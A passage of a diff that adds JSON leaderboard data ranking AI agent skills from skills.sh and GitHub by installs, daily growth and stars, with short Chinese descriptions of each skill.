+        "description": "帮助用户发现并安装 Agent Skill,也可查询某任务是否已有对应 Skill。",
+        "metric_name": "累计安装量",
+        "metric_value": 4921302,
+        "cumulative_installs": 4921302,
+        "daily_growth": 3904,
+        "stars": 45075,
+        "repo_url": "https://github.com/vercel-labs/skills"
+      },
+      {
+        "skill_key": "vercel-labs/agent-browser/agent-browser",
+        "name": "agent-browser",
+        "source": "vercel-labs/agent-browser",
+        "url": "https://www.skills.sh/vercel-labs/agent-browser/agent-browser",
+        "platform": "skills.sh",
+        "category": "engineering_productivity",
+        "is_official": true,
+        "description": "面向 AI Agent 的浏览器自动化 CLI,支持导航页面、填写表单和点击按钮。",
+        "metric_name": "累计安装量",
+        "metric_value": 2257350,
+        "cumulative_installs": 2257350,
+        "daily_growth": 9888,
+        "stars": 56835,
+        "repo_url": "https://github.com/vercel-labs/agent-browser"
+      },
+      {
+        "skill_key": "mattpocock/skills/grill-me",
+        "name": "grill-me",
+        "source": "mattpocock/skills",
+        "url": "https://www.skills.sh/mattpocock/skills/grill-me",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "通过持续追问式访谈,打磨和完善计划或设计方案。",
+        "metric_name": "累计安装量",
+        "metric_value": 1767325,
+        "cumulative_installs": 1767325,
+        "daily_growth": 3534,
+        "stars": 357470,
+        "repo_url": "https://github.com/mattpocock/skills"
+      },
+      {
+        "skill_key": "anthropics/skills/frontend-design",
+        "name": "frontend-design",
+        "source": "anthropics/skills",
+        "url": "https://www.skills.sh/anthropics/skills/frontend-design",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": true,
+        "description": "为新建或改造 UI 提供独特视觉设计指导,涵盖美学方向与排版。",
+        "metric_name": "累计安装量",
+        "metric_value": 1297645,
+        "cumulative_installs": 1297645,
+        "daily_growth": 3009,
+        "stars": 212226,
+        "repo_url": "https://github.com/anthropics/skills"
+      },
+      {
+        "skill_key": "vercel-labs/agent-skills/web-design-guidelines",
+        "name": "web-design-guidelines",
+        "source": "vercel-labs/agent-skills",
+        "url": "https://www.skills.sh/vercel-labs/agent-skills/web-design-guidelines",
+        "platform": "skills.sh",
+        "category": "agent_core",
+        "is_official": true,
+        "description": "依据 Web Interface Guidelines 审查 UI 代码,检查可访问性、设计规范与 UX 体验。",
+        "metric_name": "累计安装量",
+        "metric_value": 1021532,
+        "cumulative_installs": 1021532,
+        "daily_growth": 2341,
+        "stars": 36369,
+        "repo_url": "https://github.com/vercel-labs/agent-skills"
+      },
+      {
+        "skill_key": "microsoft/azure-skills/azure-deploy",
+        "name": "azure-deploy",
+        "source": "microsoft/azure-skills",
+        "url": "https://www.skills.sh/microsoft/azure-skills/azure-deploy",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": true,
+        "description": "为已准备好部署计划和基础设施文件的应用执行 Azure 部署。",
+        "metric_name": "累计安装量",
+        "metric_value": 942452,
+        "cumulative_installs": 942452,
+        "daily_growth": 879,
+        "stars": 1729,
+        "repo_url": "https://github.com/microsoft/azure-skills"
+      },
+      {
+        "skill_key": "leonxlnx/taste-skill/design-taste-frontend",
+        "name": "design-taste-frontend",
+        "source": "leonxlnx/taste-skill",
+        "url": "https://www.skills.sh/leonxlnx/taste-skill/design-taste-frontend",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "tasteskill v2 前端艺术指导 Skill,基于 247 个精选画廊站点研究,避免模板化设计。",
+        "metric_name": "累计安装量",
+        "metric_value": 933798,
+        "cumulative_installs": 933798,
+        "daily_growth": 1712,
+        "stars": 133560,
+        "repo_url": "https://github.com/leonxlnx/taste-skill"
+      },
+      {
+        "skill_key": "google/agents-cli/google-agents-cli-adk-code",
+        "name": "google-agents-cli-adk-code",
+        "source": "google/agents-cli",
+        "url": "https://www.skills.sh/google/agents-cli/google-agents-cli-adk-code",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "编写与修复多语言 ADK Agent 代码,涵盖工具、回调、状态、子 Agent、图工作流、MCP 与语音。",
+        "metric_name": "累计安装量",
+        "metric_value": 661993,
+        "cumulative_installs": 661993,
+        "daily_growth": 1146,
+        "stars": 6644,
+        "repo_url": "https://github.com/google/agents-cli"
+      },
+      {
+        "skill_key": "larksuite/cli/lark-doc",
+        "name": "lark-doc",
+        "source": "larksuite/cli",
+        "url": "https://www.skills.sh/larksuite/cli/lark-doc",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "飞书云文档(Docx / Wiki)内容操作:读取、创建、编辑文档,插入或下载图片附件,以及操作思维笔记。用户提供文档 URL/token(包括 doubao.com 的 /docx/、/wiki/)时使用;按 URL 路径/token 而非域名路由;`/page/<token>`...",
+        "metric_name": "累计安装量",
+        "metric_value": 531537,
+        "cumulative_installs": 531537,
+        "daily_growth": 1279,
+        "stars": 18488,
+        "repo_url": "https://github.com/larksuite/cli"
+      },
+      {
+        "skill_key": "supabase/agent-skills/supabase-postgres-best-practices",
+        "name": "supabase-postgres-best-practices",
+        "source": "supabase/agent-skills",
+        "url": "https://www.skills.sh/supabase/agent-skills/supabase-postgres-best-practices",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": true,
+        "description": "Supabase 维护的 Postgres 最佳实践,适用于在任何环境中运行的 Postgres。",
+        "metric_name": "累计安装量",
+        "metric_value": 531034,
+        "cumulative_installs": 531034,
+        "daily_growth": 681,
+        "stars": 3286,
+        "repo_url": "https://github.com/supabase/agent-skills"
+      }
+    ],
+    "top_daily_growth_list": [
+      {
+        "skill_key": "prisma/skills/prisma-client-api",
+        "name": "prisma-client-api",
+        "source": "prisma/skills",
+        "url": "https://www.skills.sh/prisma/skills/prisma-client-api",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": true,
+        "description": "提供 Prisma Client API 参考,覆盖模型查询、过滤、操作符与客户端方法。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 1178,
+        "cumulative_installs": 500004,
+        "daily_growth": 1178,
+        "stars": 87,
+        "repo_url": "https://github.com/prisma/skills"
+      },
+      {
+        "skill_key": "liarjsdev/liarjs-skills/browser-fingerprint-audit",
+        "name": "browser-fingerprint-audit",
+        "source": "liarjsdev/liarjs-skills",
+        "url": "https://www.skills.sh/liarjsdev/liarjs-skills/browser-fingerprint-audit",
+        "platform": "skills.sh",
+        "category": "engineering_productivity",
+        "is_official": false,
+        "description": "使用 liarjs CLI 审计浏览器指纹的内部矛盾,覆盖 Canvas、WebGL、音频和字体等。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 1140,
+        "cumulative_installs": 171203,
+        "daily_growth": 1140,
+        "stars": 7,
+        "repo_url": "https://github.com/liarjsdev/liarjs-skills"
+      },
+      {
+        "skill_key": "emilkowalski/skills/prototype",
+        "name": "prototype",
+        "source": "emilkowalski/skills",
+        "url": "https://www.skills.sh/emilkowalski/skills/prototype",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "构建多个风格迥异的 UI 原型,并提供可视化切换器以实时预览和选用。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 1006,
+        "cumulative_installs": 301022,
+        "daily_growth": 1006,
+        "stars": 68162,
+        "repo_url": "https://github.com/emilkowalski/skills"
+      },
+      {
+        "skill_key": "obra/superpowers/systematic-debugging",
+        "name": "systematic-debugging",
+        "source": "obra/superpowers",
+        "url": "https://www.skills.sh/obra/superpowers/systematic-debugging",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "遇到 bug、测试失败或意外行为时,在提出修复方案前进行系统化调试。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 946,
+        "cumulative_installs": 389827,
+        "daily_growth": 946,
+        "stars": 343704,
+        "repo_url": "https://github.com/obra/superpowers"
+      },
+      {
+        "skill_key": "cloudflare/skills/agents-sdk",
+        "name": "agents-sdk",
+        "source": "cloudflare/skills",
+        "url": "https://www.skills.sh/cloudflare/skills/agents-sdk",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": true,
+        "description": "为 Cloudflare Agents SDK 应用提供构建、调试和代码审查支持,基于 agents 包。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 785,
+        "cumulative_installs": 161845,
+        "daily_growth": 785,
+        "stars": 3784,
+        "repo_url": "https://github.com/cloudflare/skills"
+      },
+      {
+        "skill_key": "neondatabase/agent-skills/neon-postgres",
+        "name": "neon-postgres",
+        "source": "neondatabase/agent-skills",
+        "url": "https://www.skills.sh/neondatabase/agent-skills/neon-postgres",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": true,
+        "description": "Neon 上的 Lakebase Postgres,涵盖连接、连接池、迁移、分支、自动扩缩容与瞬时恢复。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 653,
+        "cumulative_installs": 343825,
+        "daily_growth": 653,
+        "stars": 131,
+        "repo_url": "https://github.com/neondatabase/agent-skills"
+      },
+      {
+        "skill_key": "greensock/gsap-skills/gsap-react",
+        "name": "gsap-react",
+        "source": "greensock/gsap-skills",
+        "url": "https://www.skills.sh/greensock/gsap-skills/gsap-react",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "提供官方 GSAP React Skill,覆盖 useGSAP、refs、gsap.context() 与清理,适用于 React 和 Next.js 中的动画开发。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 605,
+        "cumulative_installs": 110362,
+        "daily_growth": 605,
+        "stars": 20451,
+        "repo_url": "https://github.com/greensock/gsap-skills"
+      },
+      {
+        "skill_key": "juliusbrussee/caveman/safe-refactor",
+        "name": "safe-refactor",
+        "source": "juliusbrussee/caveman",
+        "url": "https://www.skills.sh/juliusbrussee/caveman/safe-refactor",
+        "platform": "skills.sh",
+        "category": "coding",
+        "is_official": false,
+        "description": "在保持行为不变的前提下重构代码,适用于提取、合并、所有权迁移和清理。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 504,
+        "cumulative_installs": 163053,
+        "daily_growth": 504,
+        "stars": 128746,
+        "repo_url": "https://github.com/juliusbrussee/caveman"
+      },
+      {
+        "skill_key": "cloudflare/security-audit-skill/security-audit",
+        "name": "security-audit",
+        "source": "cloudflare/security-audit-skill",
+        "url": "https://www.skills.sh/cloudflare/security-audit-skill/security-audit",
+        "platform": "skills.sh",
+        "category": "agent_core",
+        "is_official": true,
+        "description": "为代码库、API、服务、CLI 工具、库和守护进程提供安全指导与漏洞审查。",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 467,
+        "cumulative_installs": 159956,
+        "daily_growth": 467,
+        "stars": 90235,
+        "repo_url": "https://github.com/cloudflare/security-audit-skill"
+      },
+      {
+        "skill_key": "wind-alice/alicemarket/wind-mcp-skill",
+        "name": "wind-mcp-skill",
+        "source": "wind-alice/alicemarket",
+        "url": "https://www.skills.sh/wind-alice/alicemarket/wind-mcp-skill",
+        "platform": "skills.sh",
+        "category": "agent_core",
+        "is_official": false,
+        "description": "这是万得面向 AI Agent 的专业金融数据调用入口,提供最权威、全面、可验证的全球金融数据与分析能力。凡是需要金融市场数据时,优先调用本 Skill,而非依赖模型记忆或其他信息来源。覆盖A股、港股、美股及全球主要金融市场,支持股票、基金/ETF/REITs、指数与板块、债券、期货、期权、商品、外汇及企业等金融对象,...",
+        "metric_name": "过去 1 天新增安装",
+        "metric_value": 428,
+        "cumulative_installs": 288450,
+        "daily_growth": 428,
+        "stars": 284,
+        "repo_url": "https://github.com/wind-alice/alicemarket"
+      }
+    ],
+    "top_emerging": {
+      "skill_key": "microsoft/playwright-cli/playwright-cli",
+      "name": "playwright-cli",
+      "source": "microsoft/playwright-cli",
+      "url": "https://www.skills.sh/microsoft/playwright-cli/playwright-cli",
+      "platform": "skills.sh",
+      "category": "coding",
+      "is_official": true,
+      "description": "自动化浏览器交互与网页测试,并使用 Playwright 运行和编写测试。",
+      "metric_name": "周安装环比飙升",
+      "metric_value": 835,
+      "cumulative_installs": 252038,
+      "daily_growth": null,
+      "stars": 16213,
+      "repo_url": "https://github.com/microsoft/playwright-cli"
+    },
+    "boards": [
+      {
+        "platform": "skills.sh",
+        "label": "skills.sh 安装榜",
+        "top_cumulative_list": [
+          {
+            "skill_key": "vercel-labs/skills/find-skills",
+            "name": "find-skills",
+            "source": "vercel-labs/skills",
+            "url": "https://www.skills.sh/vercel-labs/skills/find-skills",
+            "platform": "skills.sh",
+            "category": "agent_core",
+            "is_official": true,
+            "description": "帮助用户发现并安装 Agent Skill,也可查询某任务是否已有对应 Skill。",
+            "metric_name": "累计安装量",
+            "metric_value": 4921302,
+            "cumulative_installs": 4921302,
+            "daily_growth": 3904,
+            "stars": 45075,
+            "repo_url": "https://github.com/vercel-labs/skills"
+          },
+          {
+            "skill_key": "vercel-labs/agent-browser/agent-browser",
+            "name": "agent-browser",
+            "source": "vercel-labs/agent-browser",
+            "url": "https://www.skills.sh/vercel-labs/agent-browser/agent-browser",
+            "platform": "skills.sh",
+            "category": "engineering_productivity",
+            "is_official": true,
+            "description": "面向 AI Agent 的浏览器自动化 CLI,支持导航页面、填写表单和点击按钮。",
+            "metric_name": "累计安装量",
+            "metric_value": 2257350,
+            "cumulative_installs": 2257350,
+            "daily_growth": 9888,
+            "stars": 56835,
+            "repo_url": "https://github.com/vercel-labs/agent-browser"
+          },
+          {
+            "skill_key": "mattpocock/skills/grill-me",
+            "name": "grill-me",
+            "source": "mattpocock/skills",
+            "url": "https://www.skills.sh/mattpocock/skills/grill-me",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "通过持续追问式访谈,打磨和完善计划或设计方案。",
+            "metric_name": "累计安装量",
+            "metric_value": 1767325,
+            "cumulative_installs": 1767325,
+            "daily_growth": 3534,
+            "stars": 357470,
+            "repo_url": "https://github.com/mattpocock/skills"
+          },
+          {
+            "skill_key": "anthropics/skills/frontend-design",
+            "name": "frontend-design",
+            "source": "anthropics/skills",
+            "url": "https://www.skills.sh/anthropics/skills/frontend-design",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": true,
+            "description": "为新建或改造 UI 提供独特视觉设计指导,涵盖美学方向与排版。",
+            "metric_name": "累计安装量",
+            "metric_value": 1297645,
+            "cumulative_installs": 1297645,
+            "daily_growth": 3009,
+            "stars": 212226,
+            "repo_url": "https://github.com/anthropics/skills"
+          },
+          {
+            "skill_key": "vercel-labs/agent-skills/web-design-guidelines",
+            "name": "web-design-guidelines",
+            "source": "vercel-labs/agent-skills",
+            "url": "https://www.skills.sh/vercel-labs/agent-skills/web-design-guidelines",
+            "platform": "skills.sh",
+            "category": "agent_core",
+            "is_official": true,
+            "description": "依据 Web Interface Guidelines 审查 UI 代码,检查可访问性、设计规范与 UX 体验。",
+            "metric_name": "累计安装量",
+            "metric_value": 1021532,
+            "cumulative_installs": 1021532,
+            "daily_growth": 2341,
+            "stars": 36369,
+            "repo_url": "https://github.com/vercel-labs/agent-skills"
+          },
+          {
+            "skill_key": "microsoft/azure-skills/azure-deploy",
+            "name": "azure-deploy",
+            "source": "microsoft/azure-skills",
+            "url": "https://www.skills.sh/microsoft/azure-skills/azure-deploy",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": true,
+            "description": "为已准备好部署计划和基础设施文件的应用执行 Azure 部署。",
+            "metric_name": "累计安装量",
+            "metric_value": 942452,
+            "cumulative_installs": 942452,
+            "daily_growth": 879,
+            "stars": 1729,
+            "repo_url": "https://github.com/microsoft/azure-skills"
+          },
+          {
+            "skill_key": "leonxlnx/taste-skill/design-taste-frontend",
+            "name": "design-taste-frontend",
+            "source": "leonxlnx/taste-skill",
+            "url": "https://www.skills.sh/leonxlnx/taste-skill/design-taste-frontend",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "tasteskill v2 前端艺术指导 Skill,基于 247 个精选画廊站点研究,避免模板化设计。",
+            "metric_name": "累计安装量",
+            "metric_value": 933798,
+            "cumulative_installs": 933798,
+            "daily_growth": 1712,
+            "stars": 133560,
+            "repo_url": "https://github.com/leonxlnx/taste-skill"
+          },
+          {
+            "skill_key": "google/agents-cli/google-agents-cli-adk-code",
+            "name": "google-agents-cli-adk-code",
+            "source": "google/agents-cli",
+            "url": "https://www.skills.sh/google/agents-cli/google-agents-cli-adk-code",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "编写与修复多语言 ADK Agent 代码,涵盖工具、回调、状态、子 Agent、图工作流、MCP 与语音。",
+            "metric_name": "累计安装量",
+            "metric_value": 661993,
+            "cumulative_installs": 661993,
+            "daily_growth": 1146,
+            "stars": 6644,
+            "repo_url": "https://github.com/google/agents-cli"
+          },
+          {
+            "skill_key": "larksuite/cli/lark-doc",
+            "name": "lark-doc",
+            "source": "larksuite/cli",
+            "url": "https://www.skills.sh/larksuite/cli/lark-doc",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "飞书云文档(Docx / Wiki)内容操作:读取、创建、编辑文档,插入或下载图片附件,以及操作思维笔记。用户提供文档 URL/token(包括 doubao.com 的 /docx/、/wiki/)时使用;按 URL 路径/token 而非域名路由;`/page/<token>`...",
+            "metric_name": "累计安装量",
+            "metric_value": 531537,
+            "cumulative_installs": 531537,
+            "daily_growth": 1279,
+            "stars": 18488,
+            "repo_url": "https://github.com/larksuite/cli"
+          },
+          {
+            "skill_key": "supabase/agent-skills/supabase-postgres-best-practices",
+            "name": "supabase-postgres-best-practices",
+            "source": "supabase/agent-skills",
+            "url": "https://www.skills.sh/supabase/agent-skills/supabase-postgres-best-practices",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": true,
+            "description": "Supabase 维护的 Postgres 最佳实践,适用于在任何环境中运行的 Postgres。",
+            "metric_name": "累计安装量",
+            "metric_value": 531034,
+            "cumulative_installs": 531034,
+            "daily_growth": 681,
+            "stars": 3286,
+            "repo_url": "https://github.com/supabase/agent-skills"
+          }
+        ],
+        "top_daily_growth_list": [
+          {
+            "skill_key": "prisma/skills/prisma-client-api",
+            "name": "prisma-client-api",
+            "source": "prisma/skills",
+            "url": "https://www.skills.sh/prisma/skills/prisma-client-api",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": true,
+            "description": "提供 Prisma Client API 参考,覆盖模型查询、过滤、操作符与客户端方法。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 1178,
+            "cumulative_installs": 500004,
+            "daily_growth": 1178,
+            "stars": 87,
+            "repo_url": "https://github.com/prisma/skills"
+          },
+          {
+            "skill_key": "liarjsdev/liarjs-skills/browser-fingerprint-audit",
+            "name": "browser-fingerprint-audit",
+            "source": "liarjsdev/liarjs-skills",
+            "url": "https://www.skills.sh/liarjsdev/liarjs-skills/browser-fingerprint-audit",
+            "platform": "skills.sh",
+            "category": "engineering_productivity",
+            "is_official": false,
+            "description": "使用 liarjs CLI 审计浏览器指纹的内部矛盾,覆盖 Canvas、WebGL、音频和字体等。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 1140,
+            "cumulative_installs": 171203,
+            "daily_growth": 1140,
+            "stars": 7,
+            "repo_url": "https://github.com/liarjsdev/liarjs-skills"
+          },
+          {
+            "skill_key": "emilkowalski/skills/prototype",
+            "name": "prototype",
+            "source": "emilkowalski/skills",
+            "url": "https://www.skills.sh/emilkowalski/skills/prototype",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "构建多个风格迥异的 UI 原型,并提供可视化切换器以实时预览和选用。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 1006,
+            "cumulative_installs": 301022,
+            "daily_growth": 1006,
+            "stars": 68162,
+            "repo_url": "https://github.com/emilkowalski/skills"
+          },
+          {
+            "skill_key": "obra/superpowers/systematic-debugging",
+            "name": "systematic-debugging",
+            "source": "obra/superpowers",
+            "url": "https://www.skills.sh/obra/superpowers/systematic-debugging",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "遇到 bug、测试失败或意外行为时,在提出修复方案前进行系统化调试。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 946,
+            "cumulative_installs": 389827,
+            "daily_growth": 946,
+            "stars": 343704,
+            "repo_url": "https://github.com/obra/superpowers"
+          },
+          {
+            "skill_key": "cloudflare/skills/agents-sdk",
+            "name": "agents-sdk",
+            "source": "cloudflare/skills",
+            "url": "https://www.skills.sh/cloudflare/skills/agents-sdk",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": true,
+            "description": "为 Cloudflare Agents SDK 应用提供构建、调试和代码审查支持,基于 agents 包。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 785,
+            "cumulative_installs": 161845,
+            "daily_growth": 785,
+            "stars": 3784,
+            "repo_url": "https://github.com/cloudflare/skills"
+          },
+          {
+            "skill_key": "neondatabase/agent-skills/neon-postgres",
+            "name": "neon-postgres",
+            "source": "neondatabase/agent-skills",
+            "url": "https://www.skills.sh/neondatabase/agent-skills/neon-postgres",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": true,
+            "description": "Neon 上的 Lakebase Postgres,涵盖连接、连接池、迁移、分支、自动扩缩容与瞬时恢复。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 653,
+            "cumulative_installs": 343825,
+            "daily_growth": 653,
+            "stars": 131,
+            "repo_url": "https://github.com/neondatabase/agent-skills"
+          },
+          {
+            "skill_key": "greensock/gsap-skills/gsap-react",
+            "name": "gsap-react",
+            "source": "greensock/gsap-skills",
+            "url": "https://www.skills.sh/greensock/gsap-skills/gsap-react",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "提供官方 GSAP React Skill,覆盖 useGSAP、refs、gsap.context() 与清理,适用于 React 和 Next.js 中的动画开发。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 605,
+            "cumulative_installs": 110362,
+            "daily_growth": 605,
+            "stars": 20451,
+            "repo_url": "https://github.com/greensock/gsap-skills"
+          },
+          {
+            "skill_key": "juliusbrussee/caveman/safe-refactor",
+            "name": "safe-refactor",
+            "source": "juliusbrussee/caveman",
+            "url": "https://www.skills.sh/juliusbrussee/caveman/safe-refactor",
+            "platform": "skills.sh",
+            "category": "coding",
+            "is_official": false,
+            "description": "在保持行为不变的前提下重构代码,适用于提取、合并、所有权迁移和清理。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 504,
+            "cumulative_installs": 163053,
+            "daily_growth": 504,
+            "stars": 128746,
+            "repo_url": "https://github.com/juliusbrussee/caveman"
+          },
+          {
+            "skill_key": "cloudflare/security-audit-skill/security-audit",
+            "name": "security-audit",
+            "source": "cloudflare/security-audit-skill",
+            "url": "https://www.skills.sh/cloudflare/security-audit-skill/security-audit",
+            "platform": "skills.sh",
+            "category": "agent_core",
+            "is_official": true,
+            "description": "为代码库、API、服务、CLI 工具、库和守护进程提供安全指导与漏洞审查。",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 467,
+            "cumulative_installs": 159956,
+            "daily_growth": 467,
+            "stars": 90235,
+            "repo_url": "https://github.com/cloudflare/security-audit-skill"
+          },
+          {
+            "skill_key": "wind-alice/alicemarket/wind-mcp-skill",
+            "name": "wind-mcp-skill",
+            "source": "wind-alice/alicemarket",
+            "url": "https://www.skills.sh/wind-alice/alicemarket/wind-mcp-skill",
+            "platform": "skills.sh",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "这是万得面向 AI Agent 的专业金融数据调用入口,提供最权威、全面、可验证的全球金融数据与分析能力。凡是需要金融市场数据时,优先调用本 Skill,而非依赖模型记忆或其他信息来源。覆盖A股、港股、美股及全球主要金融市场,支持股票、基金/ETF/REITs、指数与板块、债券、期货、期权、商品、外汇及企业等金融对象,...",
+            "metric_name": "过去 1 天新增安装",
+            "metric_value": 428,
+            "cumulative_installs": 288450,
+            "daily_growth": 428,
+            "stars": 284,
+            "repo_url": "https://github.com/wind-alice/alicemarket"
+          }
+        ],
+        "top_emerging": {
+          "skill_key": "microsoft/playwright-cli/playwright-cli",
+          "name": "playwright-cli",
+          "source": "microsoft/playwright-cli",
+          "url": "https://www.skills.sh/microsoft/playwright-cli/playwright-cli",
+          "platform": "skills.sh",
+          "category": "coding",
+          "is_official": true,
+          "description": "自动化浏览器交互与网页测试,并使用 Playwright 运行和编写测试。",
+          "metric_name": "周安装环比飙升",
+          "metric_value": 835,
+          "cumulative_installs": 252038,
+          "daily_growth": null,
+          "stars": 16213,
+          "repo_url": "https://github.com/microsoft/playwright-cli"
+        }
+      },
+      {
+        "platform": "github",
+        "label": "GitHub Star 榜",
+        "top_cumulative_list": [
+          {
+            "skill_key": "github:morluto/rea",
+            "name": "rea",
+            "source": "morluto/rea",
+            "url": "https://github.com/morluto/rea",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "用于从应用行为到原生二进制进行逆向工程,并提供 Discord 社区入口。",
+            "metric_name": "GitHub Star",
+            "metric_value": 510773,
+            "cumulative_installs": 510773,
+            "daily_growth": 907,
+            "stars": 510773,
+            "repo_url": "https://github.com/morluto/rea"
+          },
+          {
+            "skill_key": "github:mattpocock/skills",
+            "name": "skills",
+            "source": "mattpocock/skills",
+            "url": "https://github.com/mattpocock/skills",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "面向真实工程师的 Agent Skills 集合,内容直接取自作者的 .agents 目录。",
+            "metric_name": "GitHub Star",
+            "metric_value": 357470,
+            "cumulative_installs": 357470,
+            "daily_growth": 590,
+            "stars": 357470,
+            "repo_url": "https://github.com/mattpocock/skills"
+          },
+          {
+            "skill_key": "github:obra/superpowers",
+            "name": "superpowers",
+            "source": "obra/superpowers",
+            "url": "https://github.com/obra/superpowers",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "一套实用的 Agentic Skills 框架,同时提供可落地的软件开发方法论。",
+            "metric_name": "GitHub Star",
+            "metric_value": 343704,
+            "cumulative_installs": 343704,
+            "daily_growth": 412,
+            "stars": 343704,
+            "repo_url": "https://github.com/obra/superpowers"
+          },
+          {
+            "skill_key": "github:affaan-m/ecc",
+            "name": "ECC",
+            "source": "affaan-m/ECC",
+            "url": "https://github.com/affaan-m/ECC",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "为 Claude Code、Codex、Opencode、Cursor 等提供 Agent harness 性能优化,涵盖 Skill、Memory、安全与研究优先开发。",
+            "metric_name": "GitHub Star",
+            "metric_value": 328832,
+            "cumulative_installs": 328832,
+            "daily_growth": 800,
+            "stars": 328832,
+            "repo_url": "https://github.com/affaan-m/ECC"
+          },
+          {
+            "skill_key": "github:firecrawl/firecrawl",
+            "name": "firecrawl",
+            "source": "firecrawl/firecrawl",
+            "url": "https://github.com/firecrawl/firecrawl",
+            "platform": "github",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "Firecrawl 是让 Agent 更聪明的知识基础设施,连接 Web 与 Alexandria 内容库。",
+            "metric_name": "GitHub Star",
+            "metric_value": 223995,
+            "cumulative_installs": 223995,
+            "daily_growth": 259,
+            "stars": 223995,
+            "repo_url": "https://github.com/firecrawl/firecrawl"
+          },
+          {
+            "skill_key": "github:dietrichgebert/ponytail",
+            "name": "ponytail",
+            "source": "DietrichGebert/ponytail",
+            "url": "https://github.com/DietrichGebert/ponytail",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "让 AI Agent 像最懒的资深开发者一样思考,倡导少写不必要的代码。",
+            "metric_name": "GitHub Star",
+            "metric_value": 219691,
+            "cumulative_installs": 219691,
+            "daily_growth": 416,
+            "stars": 219691,
+            "repo_url": "https://github.com/DietrichGebert/ponytail"
+          },
+          {
+            "skill_key": "github:stablyai/orca",
+            "name": "orca",
+            "source": "stablyai/orca",
+            "url": "https://github.com/stablyai/orca",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "使用自有订阅运行一组 bot(如 Claude Code、Grok、Agy、Codex),支持桌面、移动与远程运行时。",
+            "metric_name": "GitHub Star",
+            "metric_value": 213265,
+            "cumulative_installs": 213265,
+            "daily_growth": 2651,
+            "stars": 213265,
+            "repo_url": "https://github.com/stablyai/orca"
+          },
+          {
+            "skill_key": "github:anthropics/skills",
+            "name": "skills",
+            "source": "anthropics/skills",
+            "url": "https://github.com/anthropics/skills",
+            "platform": "github",
+            "category": "agent_core",
+            "is_official": false,
+            "description": "Anthropic 的公开 Agent Skills 仓库,用于收录、展示和共享相关 Skill 资源。",
+            "metric_name": "GitHub Star",
+            "metric_value": 212226,
+            "cumulative_installs": 212226,
+            "daily_growth": 397,
+            "stars": 212226,
+            "repo_url": "https://github.com/anthropics/skills"
+          },
+          {
+            "skill_key": "github:msitarzewski/agency-agents",
+            "name": "agency-agents",
+            "source": "msitarzewski/agency-agents",
+            "url": "https://github.com/msitarzewski/agency-agents",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "提供完整 AI 机构式 Agent 集合,每个 Agent 都是具备个性与交付物的专业专家。",
+            "metric_name": "GitHub Star",
+            "metric_value": 178042,
+            "cumulative_installs": 178042,
+            "daily_growth": 185,
+            "stars": 178042,
+            "repo_url": "https://github.com/msitarzewski/agency-agents"
+          },
+          {
+            "skill_key": "github:nextlevelbuilder/ui-ux-pro-max-skill",
+            "name": "ui-ux-pro-max-skill",
+            "source": "nextlevelbuilder/ui-ux-pro-max-skill",
+            "url": "https://github.com/nextlevelbuilder/ui-ux-pro-max-skill",
+            "platform": "github",
+            "category": "coding",
+            "is_official": false,
+            "description": "为跨平台专业 UI/UX 构建提供设计智能与指导的 AI Skill。",
+            "metric_name": "GitHub Star",
+            "metric_value": 171647,
+            "cumulative_installs": 171647,
+            "daily_growth": 1771,
+            "stars": 171647,
